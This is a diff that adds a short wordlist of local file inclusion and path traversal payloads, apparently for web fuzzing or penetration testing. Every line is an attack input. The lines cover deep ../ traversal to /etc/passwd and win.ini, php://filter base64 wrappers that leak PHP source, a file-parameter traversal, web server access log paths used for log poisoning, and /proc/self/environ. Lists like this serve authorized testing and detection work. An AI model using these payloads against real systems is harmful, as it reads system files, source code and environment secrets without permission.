@@ -1,0 +1,10 @@
+../../../../../../../../../../etc/passwd
+/etc/passwd
+../../../../../../../../../../Windows/win.ini
+C:\Windows\win.ini
+php://filter/read=convert.base64-encode/resource=index
+php://filter/read=convert.base64-encode/resource=index.php
+/?file=../../../../../../../../../../etc/passwd
+/var/log/apache2/access.log
+/var/log/nginx/access.log
+/proc/self/environ
